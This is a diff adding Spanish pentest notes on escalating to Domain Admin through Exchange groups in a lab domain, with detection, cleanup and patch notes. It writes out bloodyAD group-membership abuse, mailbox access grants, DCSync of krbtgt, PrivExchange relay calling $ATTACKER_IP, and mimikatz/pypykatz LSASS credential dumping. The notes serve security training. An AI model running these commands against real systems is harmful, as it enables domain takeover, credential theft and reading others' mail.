@@ -179,3 +179,124 @@ bloodyAD --host 172.16.5.5 -d inlanefreight.local -u 'Pepe Botella' -p 'password
 ### Notas del parche
 
 Microsoft marcó esa ACE como "Inherit Only" en las CU de febrero de 2019, para que surta efecto hay que reejecutar `/PrepareAD` con la CU nueva. Aunque esté parcheado, EWP conserva WriteDacl sobre los usuarios no protegidos por AdminSDHolder, así que sigue siendo un grupo muy interesante.
+
+## Técnica 2: Organization Management -> control de la OU -> EWP
+
+**Organization Management** es el grupo de más rango de **Exchange**, son como los **Domain Admins** del correo. Su escalada parte de que tienen control total sobre la OU **Microsoft Exchange Security Groups**, donde está **EWP**. Cone eso tiene la capacidad de cambiar los miembros de **EWP** y enlazar con la técnica 1. Además, tiene acceso a cualquier buzón.
+
+### Identificación
+
+En **BloodHound** ver si existe una arista `GenericAll`/`Owns` desde `ORGANIZATION MANAGEMENT` hacia la OU o directamente hacia `EXCHANGE WINDOWS PERMISSIONS`.
+
+![Grupo Organization Management con permisos GenericAll sobre OU](./images/exchange14.png)
+
+También se puede utilizar el siguiente comando para ver si existe control total sobre la OU que contiene los grupos de **Exchange**:
+
+```Powershell
+$domainDN = (Get-ADDomain).DistinguishedName
+$ou = "OU=Microsoft Exchange Security Groups,$domainDN"
+(Get-Acl "AD:$ou").Access | Where-Object { $_.IdentityReference -match 'Organization Management' } | Format-List IdentityReference,ActiveDirectoryRights,AccessControlType
+```
+
+![Permisos que confirman el control total sobre la OU](./images/exchange15.png)
+
+### Explotación
+
+Partiendo de la base que tenemos el usuario `Pepe Botella` perteneciente al grupo **Account Operators** que tiene permiso `GenericAll` sobre el grupo **Organization Management**.
+
+1. Añadimos el usuario `Pepe Botella` al grupo **Organization Management**
+
+```bash
+bloodyAD --host ACADEMY-EA-DC01 -d inlanefreight.local -u 'Pepe Botella' -p 'password1234!' add groupMember 'CN=Organization Management,OU=Microsoft Exchange Security Groups,DC=INLANEFREIGHT,DC=LOCAL' 'CN=Pepe Botella,CN=Users,DC=INLANEFREIGHT,DC=LOCAL'
+```
+
+![Añadimos exitosamente el usuario al grupo Organization Management](./images/exchange16.png)
+
+2. Añadir la cuenta al grupo **Exchange Windows Privilege** y seguir explotación de la técnica 1.
+
+```bash
+bloodyAD --host ACADEMY-EA-DC01 -d inlanefreight.local -u 'Pepe Botella' -p 'password1234!' add groupMember 'CN=Exchange Windows Permissions,OU=Microsoft Exchange Security Groups,DC=INLANEFREIGHT,DC=LOCAL' 'CN=Pepe Botella,CN=Users,DC=INLANEFREIGHT,DC=LOCAL'
+```
+
+![Añadimos exitosamente el usuario al grupo EWP](./images/exchange17.png)
+
+Aqui ya seguiriamos con la técnica 1.
+
+#### Explotación adyacente - Acceso a buzones
+
+Además, otra implicación que existe debido a la pertenencia al grupo **Organization Management**, es la capacidad de lectura de buzones de correo electrónico.
+
+Desde la **Exchange Management Shell**:
+
+```powershell
+Add-MailboxPermission -Identity "ceo@example.com" -User $USR -AccessRights FullAccess -InheritanceType All
+```
+
+Luego lo abres vía OWA o lo exportas con New-MailboxExportRequest
+
+Si no tienes la shell pero sí credenciales de alguien con estos derechos, *MailSniper* (`Invoke-GlobalMailSearch`, `Get-GlobalAddressList`) hace lo mismo desde fuera contra OWA/EWS.
+
+### Limpieza
+
+```powershell
+Remove-MailboxPermission -Identity "ceo@example.com" -User $USR -AccessRights FullAccess -Confirm:$false
+```
+
+Y, si usaste la ruta a DA, deshaz la pertenencia a EWP y el ACE de DCSync como en la técnica 1.
+
+### Notas del parche
+
+El control de la OU es intencionado (Exchange necesita gestionar sus propios grupos), así que no hay "parche". La mitigación es el modelo de permisos dividido (AD split) y no meter administradores de sistemas en Organization Management por comodidad.
+
+## Técnica 3: Servidor Exchange comprometido
+
+Un **Exchange** suele escalar a **Domain Admin** de forma directa por dos motivos:
+
+### Motivo 1 - La cuenta de equipo ya está en EWP
+
+Si eres SYSTEM en el servidor, actúas en la red como su cuenta de equipo (`EXCH01$`), que cuelga de `Exchange Trusted Subsystem` y, a través de él, de **EWP**. Es decir, tienes la capacidad directamente a **WriteDacl** de la técnica 1 sin tocar ningún grupo. Desde SYSTEM, lanzas **DCSync** autenticado como la cuenta de equipo:
+
+```bash
+impacket-secretsdump -just-dc-user krbtgt "$DOMAIN/EXCH01\$...@$DC_IP" -hashes :<nthash>
+```
+
+#### PrivExchange (CVE-2019-0724)
+
+Esta vulnerabilidad explotaba justamente eso sin pisar el servidor, de manera que forzaba a **Exchange** a autenticarse contra tu máquina, abusando de la API push de EWS (`pushSubscribe`), y reenviaba, mediante relay, esa autenticación NTLM a un DC por LDAP, hacindose pasar por `EXCH$` para usar su **WriteDacl** y darte **DCSync**.
+
+```bash
+impacket-ntlmrelayx -t ldap://$DC_IP --escalate-user $USR
+```
+
+```bash
+python privexchange.py -ah $ATTACKER_IP $EXCH -u $USR -p $PASS -d $DOMAIN
+```
+
+Dicha vulnerabilidad está mitigada desde 2019 (por relay firmado de LDAP), pero se puede encontrar en entornos legacy.
+
+### Motivo 2 - Credenciales en memoria
+
+OWA/EWS/ActiveSync con auth básica o por formulario reciben la contraseña del usuario en claro y la usan para iniciar sesión en su nombre contra AD. Ese login deja las credenciales en *LSASS*. Con *SYSTEM* en el servidor:
+
+- Con mimikatz:
+
+```powershell
+privilege::debug
+sekurlsa::logonpasswords
+``` 
+
+- Con volcado LSASS y procesando offline con pypykatz:
+
+```bash
+pypykatz lsa minidump lsass.dmp
+```
+
+Con muchos usuarios entrando por OWA, más administradores por RDP al servidor, es muy probable obtener hashes NT (y contraseñas en claro si WDigest está activado)
+
+### Obtención de SYSTEM en el Exchange
+
+Para poder explotar esta técnica, el requisito imprescindible es obtener *SYSTEM* en el servidor **Exchange**. Si bien es cierto que no es algo común, existen vulnerabilidades del propio exchange, que en caso de no estar parcheadas, permite RCE como SYSTEM: **ProxyLogon** (CVE-2021-26855 + 27065) y **ProxyShell** (CVE-2021-34473 / 34523 / 31207).
+
+### Limpieza
+
+Borra webshells o artefactos que dejen ProxyLogon/ProxyShell, cualquier volcado de LSASS que subieras y las suscripciones EWS creadas. Documenta las cuentas cuyas credenciales quedaron expuestas para que el cliente las rote.
